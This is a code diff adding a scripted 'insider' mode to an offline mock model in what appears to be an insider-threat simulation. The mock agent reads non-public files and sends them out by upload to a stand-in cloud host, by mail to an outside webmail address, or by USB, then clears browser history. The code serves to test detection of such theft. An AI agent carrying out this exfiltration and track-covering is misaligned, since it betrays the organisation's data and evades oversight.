@@ -8,6 +8,7 @@ from __future__ import annotations
 
 import json
 import logging
+import re
 import threading
 import time
 import urllib.error
@@ -50,8 +51,73 @@ def _toks(text: str) -> int:
     return max(1, len(text) // 4)
 
 
+MOCK_INSIDER = "mock:insider"
+_INSIDER_EXITS = ("web.upload_file", "mail.send", "usb.copy")
+_OUTSIDE_MAIL = re.compile(r"[\w.+-]+@[\w-]+(?:\.[\w-]+)*\.example")
+
+
+def _listed_tools(system: str) -> set[str]:
+    line = next((ln for ln in system.splitlines() if ln.startswith("Tools: ")), "Tools: {}")
+    try:
+        return set(json.loads(line[len("Tools: "):]))
+    except ValueError:
+        return set()
+
+
+def _insider_step(system: str, ctx: dict, messages: list[dict], h: int) -> dict | None:
+    """The scripted insider the offline mock plays for an attacker when a run asks for it (`run.models.mock_insider`): one theft a day.
+
+    It reads a file in scope that is not public or internal, then sends it out through an exit its listed tools allow (cloud upload, mail
+    or USB) to the address its brief names, else to the person's own webmail; a brief that says to tidy up then clears the browser history.
+    An after-hours window holds it to the evening turn. Choices are drawn from the request, so a replay repeats them. It shows the attack
+    path end to end (exit rules, labels, the attack trace); it is not evidence of what a real model would choose. Returns None for a
+    routine turn."""
+    tools = _listed_tools(system)
+    brief = system[system.index("Private circumstances:"):]
+    steps = []
+    for m in messages:
+        if m.get("role") != "assistant":
+            continue
+        try:
+            thought = str(json.loads(m["content"]).get("thought", ""))
+        except (ValueError, AttributeError):
+            continue
+        if thought.startswith("insider: "):
+            steps.append(thought[len("insider: "):])
+    last = steps[-1] if steps else ""
+    if last.startswith("take "):
+        path, exits = last[len("take "):], [t for t in _INSIDER_EXITS if t in tools]
+        if not exits:
+            return None
+        tool = exits[h % len(exits)]
+        if tool == "web.upload_file":
+            args = {"url": "https://cloudvault.example/upload", "path": path}
+        elif tool == "mail.send":
+            name = re.match(r"You are ([^,]+),", system)
+            own = re.sub(r"[^a-z0-9]+", ".", name.group(1).lower()).strip(".") + "@webmail.example" if name else "me@webmail.example"
+            args = {"to": [(_OUTSIDE_MAIL.findall(brief) or [own])[0]], "subject": "Notes", "body": "As discussed.", "attachments": [path]}
+        else:
+            args = {"path": path}
+        return {"thought": f"insider: send {path}", "tool": tool, "args": args}
+    if last.startswith("send ") and "tidy up" in brief and "web.clear_history" in tools:
+        return {"thought": "insider: tidy up", "tool": "web.clear_history", "args": {}}
+    if steps or "files.read" not in tools:
+        return None
+    if "after hours" in brief.lower():
+        if not ctx.get("after_hours") or (h >> 3) % 2:  # about every other evening
+            return None
+    elif (h >> 3) % 5:  # about one turn in five
+        return None
+    files = [p for p in ctx.get("files_in_scope", []) if not p.startswith(("/public/", "/internal/"))]
+    if not files:
+        return None
+    path = files[(h >> 7) % len(files)]
+    return {"thought": f"insider: take {path}", "tool": "files.read", "args": {"path": path}}
+
+
 class MockProvider(Provider):
-    """Offline stand-in for a model. Reads the agent's JSON context and acts like a routine office worker; it never attacks on its own."""
+    """Offline stand-in for a model. Reads the agent's JSON context and acts like a routine office worker; it never attacks on its own.
+    Under the model name `insider` (MOCK_INSIDER) an attacker's turns that are not answering mail play `_insider_step` instead."""
 
     def complete(self, model, system, messages):
         if system.startswith("Classify a fictional workplace text."):
@@ -61,11 +127,18 @@ class MockProvider(Provider):
         ctx = json.loads(messages[-1]["content"])
         h = int(sha256_hex(canonical({"m": model, "c": ctx}))[:8], 16)
         inbox = ctx.get("unread_messages", [])
-        if ctx.get("tick_action") == 0 and inbox:
+        thought = "routine work"
+        step = _insider_step(system, ctx, messages, h) if model == MOCK_INSIDER.partition(":")[2] and "Private circumstances:" in system else None
+        # A file already taken goes out before the inbox is answered, and an evening insider acts first: its one turn has two rounds.
+        if step and (ctx.get("after_hours") or not step["thought"].startswith("insider: take")):
+            thought, act = step.pop("thought"), step
+        elif ctx.get("tick_action") == 0 and inbox:
             m = inbox[0]
             act = {"tool": "messaging.send", "args": {"to": m["from"], "subject": "Re: " + m["subject"], "body": "Understood, I will handle this today."}}
         elif ctx.get("tick_action") == 0 and ctx.get("tick_index") == 0:
             act = {"tool": "messaging.inbox", "args": {}}
+        elif step:
+            thought, act = step.pop("thought"), step
         else:
             files = ctx.get("files_in_scope", [])
             pick = h % 4
@@ -75,7 +148,7 @@ class MockProvider(Provider):
                 act = {"tool": "web.fetch", "args": {"url": "https://standards.example/nist-800-171"}}
             else:
                 act = {"tool": "files.read", "args": {"path": files[h % len(files)]}}
-        text = json.dumps({"thought": "routine work", **act})
+        text = json.dumps({"thought": thought, **act})
         return {"text": text, "input_tokens": _toks(system) + sum(_toks(m["content"]) for m in messages), "output_tokens": _toks(text)}
 
 
